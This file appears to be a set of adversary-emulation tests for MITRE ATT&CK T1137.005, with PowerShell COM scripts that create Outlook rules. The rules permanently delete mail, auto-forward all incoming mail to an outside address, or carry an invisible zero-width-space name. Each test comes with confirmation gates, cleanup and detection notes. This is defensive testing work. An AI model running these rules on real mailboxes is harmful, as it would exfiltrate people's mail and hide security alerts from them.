@@ -1,0 +1,458 @@
+attack_technique: T1137.005
+display_name: 'Office Application Startup: Outlook Rules'
+tactics:
+  - persistence
+description: |
+  Adversaries create Outlook rules to keep access and hide activity: rules that forward mail outside the organisation, delete replies and alerts, or (in older Outlook versions) start programs. Rules created through Outlook's COM interface sync to Exchange and Microsoft 365 and keep working after a password reset.
+
+  The tests that add rules need your confirmation and remove them straight away.
+defenses:
+  - Blocking automatic external forwarding at the mail gateway or tenant.
+  - Alerting on New-InboxRule and UpdateInboxRules with forwarding, deletion or blank names.
+tests:
+  - id: 4c889f0a-9e9f-4e85-963f-e61361419d1b
+    name: Outlook rule that permanently deletes mail with a given subject
+    description: Creates an Outlook rule through COM that permanently deletes incoming mail with a chosen subject,
+      as attackers do to hide replies and security alerts.
+    source:
+      type: art
+      art_guid: ffadc988-b682-4a68-bd7e-4803666be637
+      art_name: Outlook Rule - Subject Trigger with DeletePermanently Action via COM Object
+      changes: Rules are saved to the mailbox (on Exchange and Microsoft 365 they sync to the server), so you must
+        set confirm_mailbox_change=yes; the rule name must not exist beforehand; the test checks the rule was saved,
+        and cleanup removes it at once and checks it is gone; Outlook may show a security prompt for programmatic
+        access if no antivirus is registered.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      rule_name:
+        description: Rule name.
+        type: string
+        default: SimTest_T1137005_SubjectTrigger
+      trigger_subject:
+        description: Subject that triggers the rule.
+        type: string
+        default: simtest-trigger
+      confirm_mailbox_change:
+        description: Set to yes to confirm a rule may be added to this mailbox for the test (it is removed again straight
+          away).
+        type: string
+        default: 'no'
+    dependencies:
+      - check: |-
+          $c = (Get-ItemProperty "REGISTRY::HKEY_CLASSES_ROOT\Outlook.Application\CLSID" -ErrorAction SilentlyContinue).'(Default)'
+          if ($c) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Classic Outlook is installed with a mail profile (the new Outlook has no COM automation)
+      - check: |-
+          $p = New-Object Security.Principal.WindowsPrincipal([Security.Principal.WindowsIdentity]::GetCurrent())
+          if ($p.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The test runs unelevated (Outlook COM fails with 0x80080005 when elevated)
+      - check: if ("#{confirm_mailbox_change}" -eq "yes") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: confirm_mailbox_change is yes
+      - check: |-
+          $outlook = New-Object -ComObject Outlook.Application
+          $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+          if ((@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No rule with that name exists
+    execute:
+      shell: powershell
+      command: |
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        $rule = $rules.Create("#{rule_name}", 0)
+        $rule.Conditions.Subject.Enabled = $true
+        $rule.Conditions.Subject.Text = @("#{trigger_subject}")
+        $rule.Actions.DeletePermanently.Enabled = $true
+        $rule.Enabled = $true
+        $rules.Save()
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        if (-not (@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 }
+        Write-Output "Rule saved"
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The rule is saved in the mailbox.
+    cleanup:
+      shell: powershell
+      command: |
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        $removed = $false
+        for ($i = $rules.Count; $i -ge 1; $i--) { if ($rules.Item($i).Name -eq "#{rule_name}") { $rules.Remove($i); $removed = $true } }
+        if ($removed) { $rules.Save() }
+      verify: |-
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        if ((@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Outlook rules created outside the Outlook UI: Outlook.Application COM automation from PowerShell or
+        scripts (Rules.Create, Rules.Save), rules that forward to external addresses or delete mail permanently, rules
+        with blank or invisible names; in Exchange and Microsoft 365, the audit events New-InboxRule, Set-InboxRule
+        and UpdateInboxRules.'
+      false_positives: Users create rules all the time, but through Outlook itself; COM-created rules, external forwarding
+        and hidden names are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1137/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1137.005/T1137.005.yaml
+
+  - id: f36d7977-5bd0-4206-b8a2-31d92a5a11f7
+    name: Outlook rule that permanently deletes mail from a given sender
+    description: Creates an Outlook rule through COM that permanently deletes incoming mail from a chosen sender.
+    source:
+      type: art
+      art_guid: bddfd8d4-7687-4971-b611-50a537ab3ab4
+      art_name: Outlook Rule - Sender Address Trigger with DeletePermanently Action via COM Object
+      changes: Rules are saved to the mailbox (on Exchange and Microsoft 365 they sync to the server), so you must
+        set confirm_mailbox_change=yes; the rule name must not exist beforehand; the test checks the rule was saved,
+        and cleanup removes it at once and checks it is gone; Outlook may show a security prompt for programmatic
+        access if no antivirus is registered. The default sender uses the reserved .invalid domain.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      rule_name:
+        description: Rule name.
+        type: string
+        default: SimTest_T1137005_SenderTrigger
+      trigger_sender:
+        description: Sender that triggers the rule.
+        type: string
+        default: simtest-sender@example.invalid
+      confirm_mailbox_change:
+        description: Set to yes to confirm a rule may be added to this mailbox for the test (it is removed again straight
+          away).
+        type: string
+        default: 'no'
+    dependencies:
+      - check: |-
+          $c = (Get-ItemProperty "REGISTRY::HKEY_CLASSES_ROOT\Outlook.Application\CLSID" -ErrorAction SilentlyContinue).'(Default)'
+          if ($c) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Classic Outlook is installed with a mail profile (the new Outlook has no COM automation)
+      - check: |-
+          $p = New-Object Security.Principal.WindowsPrincipal([Security.Principal.WindowsIdentity]::GetCurrent())
+          if ($p.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The test runs unelevated (Outlook COM fails with 0x80080005 when elevated)
+      - check: if ("#{confirm_mailbox_change}" -eq "yes") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: confirm_mailbox_change is yes
+      - check: |-
+          $outlook = New-Object -ComObject Outlook.Application
+          $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+          if ((@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No rule with that name exists
+    execute:
+      shell: powershell
+      command: |
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        $rule = $rules.Create("#{rule_name}", 0)
+        $rule.Conditions.From.Enabled = $true
+        $rule.Conditions.From.Recipients.Add("#{trigger_sender}") | Out-Null
+        $rule.Conditions.From.Recipients.ResolveAll() | Out-Null
+        $rule.Actions.DeletePermanently.Enabled = $true
+        $rule.Enabled = $true
+        $rules.Save()
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        if (-not (@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 }
+        Write-Output "Rule saved"
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The rule is saved in the mailbox.
+    cleanup:
+      shell: powershell
+      command: |
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        $removed = $false
+        for ($i = $rules.Count; $i -ge 1; $i--) { if ($rules.Item($i).Name -eq "#{rule_name}") { $rules.Remove($i); $removed = $true } }
+        if ($removed) { $rules.Save() }
+      verify: |-
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        if ((@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Outlook rules created outside the Outlook UI: Outlook.Application COM automation from PowerShell or
+        scripts (Rules.Create, Rules.Save), rules that forward to external addresses or delete mail permanently, rules
+        with blank or invisible names; in Exchange and Microsoft 365, the audit events New-InboxRule, Set-InboxRule
+        and UpdateInboxRules.'
+      false_positives: Users create rules all the time, but through Outlook itself; COM-created rules, external forwarding
+        and hidden names are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1137/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1137.005/T1137.005.yaml
+
+  - id: c1ff2a51-c861-427d-bbad-449050d5c152
+    name: Outlook rule that forwards all incoming mail to an outside address
+    description: Creates an Outlook rule through COM that forwards every incoming message to an external address,
+      the classic mailbox exfiltration rule.
+    source:
+      type: art
+      art_guid: b0bd3d76-a57c-4699-83f4-8cd798dd09bd
+      art_name: Outlook Rule - Auto-Forward Emails to External Address via COM Object
+      changes: Rules are saved to the mailbox (on Exchange and Microsoft 365 they sync to the server), so you must
+        set confirm_mailbox_change=yes; the rule name must not exist beforehand; the test checks the rule was saved,
+        and cleanup removes it at once and checks it is gone; Outlook may show a security prompt for programmatic
+        access if no antivirus is registered. The default address uses the reserved .invalid domain, so nothing can
+        be delivered; any mail that arrives while the rule exists produces a bounce. Many tenants block automatic
+        external forwarding, which is a useful result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      rule_name:
+        description: Rule name.
+        type: string
+        default: SimTest_T1137005_ForwardExfil
+      forward_to_address:
+        description: Address to forward to.
+        type: string
+        default: simtest-exfil@example.invalid
+      confirm_mailbox_change:
+        description: Set to yes to confirm a rule may be added to this mailbox for the test (it is removed again straight
+          away).
+        type: string
+        default: 'no'
+    dependencies:
+      - check: |-
+          $c = (Get-ItemProperty "REGISTRY::HKEY_CLASSES_ROOT\Outlook.Application\CLSID" -ErrorAction SilentlyContinue).'(Default)'
+          if ($c) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Classic Outlook is installed with a mail profile (the new Outlook has no COM automation)
+      - check: |-
+          $p = New-Object Security.Principal.WindowsPrincipal([Security.Principal.WindowsIdentity]::GetCurrent())
+          if ($p.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The test runs unelevated (Outlook COM fails with 0x80080005 when elevated)
+      - check: if ("#{confirm_mailbox_change}" -eq "yes") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: confirm_mailbox_change is yes
+      - check: |-
+          $outlook = New-Object -ComObject Outlook.Application
+          $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+          if ((@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No rule with that name exists
+    execute:
+      shell: powershell
+      command: |
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        $rule = $rules.Create("#{rule_name}", 0)
+        $rule.Actions.Forward.Enabled = $true
+        $rule.Actions.Forward.Recipients.Add("#{forward_to_address}") | Out-Null
+        $rule.Actions.Forward.Recipients.ResolveAll() | Out-Null
+        $rule.Enabled = $true
+        $rules.Save()
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        if (-not (@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 }
+        Write-Output "Rule saved"
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The rule is saved in the mailbox.
+    cleanup:
+      shell: powershell
+      command: |
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        $removed = $false
+        for ($i = $rules.Count; $i -ge 1; $i--) { if ($rules.Item($i).Name -eq "#{rule_name}") { $rules.Remove($i); $removed = $true } }
+        if ($removed) { $rules.Save() }
+      verify: |-
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        if ((@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains "#{rule_name}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Outlook rules created outside the Outlook UI: Outlook.Application COM automation from PowerShell or
+        scripts (Rules.Create, Rules.Save), rules that forward to external addresses or delete mail permanently, rules
+        with blank or invisible names; in Exchange and Microsoft 365, the audit events New-InboxRule, Set-InboxRule
+        and UpdateInboxRules.'
+      false_positives: Users create rules all the time, but through Outlook itself; COM-created rules, external forwarding
+        and hidden names are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1137/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1137.005/T1137.005.yaml
+
+  - id: 5c3fa8b1-f002-43b3-a347-8f8074b2c21a
+    name: Outlook rules listed through COM
+    description: Lists the mailbox's Outlook rules through COM, as attackers do before adding or hiding their own.
+    source:
+      type: art
+      art_guid: 5ff5249a-5807-480e-ab52-c430497a8a25
+      art_name: Outlook Rules - Enumerate Existing Rules via PowerShell COM Object
+      changes: Runs only unelevated with classic Outlook; success checks the rules could be read (an empty list is
+        a valid answer).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |-
+          $c = (Get-ItemProperty "REGISTRY::HKEY_CLASSES_ROOT\Outlook.Application\CLSID" -ErrorAction SilentlyContinue).'(Default)'
+          if ($c) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Classic Outlook is installed with a mail profile (the new Outlook has no COM automation)
+      - check: |-
+          $p = New-Object Security.Principal.WindowsPrincipal([Security.Principal.WindowsIdentity]::GetCurrent())
+          if ($p.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The test runs unelevated (Outlook COM fails with 0x80080005 when elevated)
+    execute:
+      shell: powershell
+      command: |
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        Write-Output "Total rules found: $($rules.Count)"
+        for ($i = 1; $i -le $rules.Count; $i++) { $r = $rules.Item($i); Write-Output "Rule $i : Name='$($r.Name)' | Enabled=$($r.Enabled)" }
+        if ($null -eq $rules) { exit 1 }
+        exit 0
+      timeout_seconds: 300
+    success_criteria: The rules are listed.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Outlook rules created outside the Outlook UI: Outlook.Application COM automation from PowerShell or
+        scripts (Rules.Create, Rules.Save), rules that forward to external addresses or delete mail permanently, rules
+        with blank or invisible names; in Exchange and Microsoft 365, the audit events New-InboxRule, Set-InboxRule
+        and UpdateInboxRules.'
+      false_positives: Users create rules all the time, but through Outlook itself; COM-created rules, external forwarding
+        and hidden names are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1137/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1137.005/T1137.005.yaml
+
+  - id: d4794813-8517-431b-a5e5-d662fe094689
+    name: Outlook rule with an invisible name (zero-width space)
+    description: Creates an Outlook rule through COM whose name is a single zero-width space, so it shows as blank
+      in Outlook's rule list; its action only plays a sound.
+    source:
+      type: art
+      art_guid: cb814cf8-24f2-41dc-a1cd-1c2073276d4a
+      art_name: Outlook Rule - Create Rule with Obfuscated Blank Name (MAPI Evasion)
+      changes: Rules are saved to the mailbox (on Exchange and Microsoft 365 they sync to the server), so you must
+        set confirm_mailbox_change=yes; the rule name must not exist beforehand; the test checks the rule was saved,
+        and cleanup removes it at once and checks it is gone; Outlook may show a security prompt for programmatic
+        access if no antivirus is registered. The name is built from [char]0x200B in the test itself instead of through
+        a temporary script written to TEMP, as ART does.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      trigger_subject:
+        description: Subject that triggers the rule.
+        type: string
+        default: simtest-hidden
+      sound_file_path:
+        description: Sound the rule plays.
+        type: string
+        default: C:\Windows\Media\notify.wav
+      confirm_mailbox_change:
+        description: Set to yes to confirm a rule may be added to this mailbox for the test (it is removed again straight
+          away).
+        type: string
+        default: 'no'
+    dependencies:
+      - check: |-
+          $c = (Get-ItemProperty "REGISTRY::HKEY_CLASSES_ROOT\Outlook.Application\CLSID" -ErrorAction SilentlyContinue).'(Default)'
+          if ($c) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Classic Outlook is installed with a mail profile (the new Outlook has no COM automation)
+      - check: |-
+          $p = New-Object Security.Principal.WindowsPrincipal([Security.Principal.WindowsIdentity]::GetCurrent())
+          if ($p.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The test runs unelevated (Outlook COM fails with 0x80080005 when elevated)
+      - check: if ("#{confirm_mailbox_change}" -eq "yes") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: confirm_mailbox_change is yes
+      - check: |-
+          $hidden = [string][char]0x200B
+          $outlook = New-Object -ComObject Outlook.Application
+          $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+          if ((@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains $hidden)) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No rule with that name exists
+    execute:
+      shell: powershell
+      command: |
+        $hidden = [string][char]0x200B
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        $rule = $rules.Create($hidden, 0)
+        $rule.Conditions.Subject.Enabled = $true
+        $rule.Conditions.Subject.Text = @("#{trigger_subject}")
+        $rule.Actions.PlaySound.Enabled = $true
+        $rule.Actions.PlaySound.FilePath = "#{sound_file_path}"
+        $rule.Enabled = $true
+        $rules.Save()
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        if (-not (@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains $hidden)) { exit 1 }
+        Write-Output "Rule saved"
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The rule is saved in the mailbox.
+    cleanup:
+      shell: powershell
+      command: |
+        $hidden = [string][char]0x200B
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        $removed = $false
+        for ($i = $rules.Count; $i -ge 1; $i--) { if ($rules.Item($i).Name -eq $hidden) { $rules.Remove($i); $removed = $true } }
+        if ($removed) { $rules.Save() }
+      verify: |-
+        $hidden = [string][char]0x200B
+        $outlook = New-Object -ComObject Outlook.Application
+        $rules = $outlook.GetNamespace("MAPI").DefaultStore.GetRules()
+        if ((@(for ($i = 1; $i -le $rules.Count; $i++) { $rules.Item($i).Name }) -contains $hidden)) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Outlook rules created outside the Outlook UI: Outlook.Application COM automation from PowerShell or
+        scripts (Rules.Create, Rules.Save), rules that forward to external addresses or delete mail permanently, rules
+        with blank or invisible names; in Exchange and Microsoft 365, the audit events New-InboxRule, Set-InboxRule
+        and UpdateInboxRules.'
+      false_positives: Users create rules all the time, but through Outlook itself; COM-created rules, external forwarding
+        and hidden names are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1137/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1137.005/T1137.005.yaml
